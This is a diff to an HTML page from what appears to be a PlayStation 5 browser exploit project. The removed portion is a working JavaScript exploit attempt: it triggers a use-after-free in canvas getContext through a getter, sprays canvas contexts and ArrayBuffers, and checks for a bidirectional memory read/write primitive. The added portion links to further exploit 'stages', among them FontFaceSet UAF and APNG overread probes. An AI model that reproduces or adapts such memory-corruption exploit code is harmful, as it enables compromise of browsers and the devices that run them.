@@ -1,101 +1,11 @@
 <!DOCTYPE html>
 <html>
 <head><meta charset="utf-8"><title>PS5</title></head>
-<body style="background:#111;color:#0f0;font-family:monospace;padding:10px;font-size:12px">
-<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
-<pre id="o"></pre>
-<script>
-var O=document.getElementById("o");
-function L(s){O.textContent+=s+"\n";try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s+'"}');}catch(e){}}
-
-var B=new ArrayBuffer(8),F=new Float64Array(B),U=new Uint8Array(B);
-function hex(f){F[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+U[i].toString(16)).slice(-2);return "0x"+h;}
-
-function go(){
-document.getElementById("b").style.display="none";
-L("1 start");
-var c=document.createElement("canvas");
-L("2 canvas created");
-c.width=1;c.height=1;
-L("3 size set");
-var d=null,o={};
-Object.defineProperty(o,"alpha",{get:function(){d=c.getContext("2d");return true;}});
-L("4 getter defined");
-c.getContext("bitmaprenderer",o);
-L("5 bitmaprenderer done, d="+(d?"YES":"NO"));
-if(!d){L("UAF FAIL: no d");return;}
-L("6 checking getContext2d...");
-var check=c.getContext("2d");
-L("7 check="+(check?"EXISTS":"null"));
-if(check){L("UAF FAIL: ctx exists");return;}
-d.lineWidth=1337.1337;
-L("8 UAF OK");
-
-var S=[];
-for(var i=0;i<20;i++){
-  var sc=document.createElement("canvas");sc.width=1;sc.height=1;
-  var sx=sc.getContext("2d");
-  if(sx){sx.lineWidth=100+i;S.push(sx);}
-}
-var lw=d.lineWidth,ai=-1;
-for(var i=0;i<S.length;i++){if(Math.abs(lw-(100+i))<0.01){ai=i;break;}}
-if(ai<0){L("No alias lw="+lw);return;}
-L("Alias: spray["+ai+"]");
-var v=S[ai];
-
-L("--- Vector UAF ---");
-var big=[];for(var i=0;i<32;i++)big.push(i+1.5);
-d.setLineDash(big);
-L("Set 32-elem dash");
-var rd=v.getLineDash();
-L("Victim reads "+rd.length+" elems");
-
-v.setLineDash([1,1]);
-L("Victim shrink to [1,1]");
-
-var AB=[];
-for(var i=0;i<12;i++){
-  var ab=new ArrayBuffer(128);
-  var u=new Uint8Array(ab);
-  for(var j=0;j<128;j++)u[j]=0xBE;
-  u[0]=0xDE;u[1]=i;
-  AB.push({u8:u,f32:new Float32Array(ab)});
-}
-L("Sprayed 12x128B ABs");
-
-d.setLineDash(big);
-L("Re-set 32-elem dash");
-
-for(var i=0;i<AB.length;i++){
-  var hit=false;
-  for(var j=0;j<32;j++){
-    if(Math.abs(AB[i].f32[j]-(j+1.5))<0.01){hit=true;break;}
-  }
-  if(hit){
-    L("[+] AB["+i+"] has lineDash data!");
-    var dump="";for(var j=0;j<8;j++)dump+=AB[i].f32[j].toFixed(1)+" ";
-    L("  "+dump);
-    AB[i].f32[0]=999.0;
-    var ck=d.getLineDash();
-    L("  AB write 999, dash[0]="+ck[0]);
-    if(Math.abs(ck[0]-999)<0.01)L("[+] VECTOR R/W!");
-    break;
-  }
-  if(AB[i].u8[0]!==0xDE)L("AB["+i+"] byte0=0x"+AB[i].u8[0].toString(16));
-}
-
-var big2=[];for(var i=0;i<32;i++)big2.push(777+i);
-d.setLineDash(big2);
-for(var i=0;i<AB.length;i++){
-  if(Math.abs(AB[i].f32[0]-777)<0.01){
-    L("[+] AB["+i+"] sees dash! f32[0]="+AB[i].f32[0]);
-    L("[+] BIDIRECTIONAL VECTOR R/W!");
-    break;
-  }
-}
-
-L("=== DONE ===");
-}
-</script>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:20px;font-size:16px">
+<h2>PS5 Stage 8</h2>
+<p><a href="/stage8-fontface.html" style="color:#0f0;font-size:20px">A: FontFaceSet UAF Probe</a></p>
+<p><a href="/stage8-apng.html" style="color:#0f0;font-size:20px">B: APNG Overread Probe</a></p>
+<hr style="border-color:#333">
+<p style="color:#666;font-size:12px">Previous: <a href="/canvas-exploit5.html" style="color:#666">S5</a> | <a href="/canvas-exploit6.html" style="color:#666">S6</a></p>
 </body>
 </html>
